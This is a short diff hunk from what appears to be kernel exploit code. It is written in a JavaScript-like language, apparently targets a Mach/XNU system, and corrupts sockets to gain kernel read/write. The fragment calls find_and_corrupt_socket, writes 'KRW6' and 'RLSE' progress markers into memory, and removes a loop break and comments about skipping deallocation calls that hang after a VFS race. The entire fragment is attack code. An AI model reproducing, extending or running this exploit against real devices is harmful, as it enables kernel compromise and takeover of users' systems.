@@ -1433,11 +1433,6 @@
         let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
         uwrite64(_marker_surface + 0x3F08n, 0x4b52573600000000n); // "KRW6" — done, no loop
         uwrite64(_marker_surface + 0x3F68n, fac_result);
-        // Skip mach_vm_deallocate (hangs) — let kernel cleanup on exit
-        // Skip mach_port_deallocate too — can hang after VFS race
-        if (success) {
-          break;
-        }
       }
       uwrite64(_marker_surface + 0x3F08n, 0x524c534500000000n); // "RLSE\0\0\0\0"
       // Skip sockets_release — mach_port_deallocate can hang after VFS race
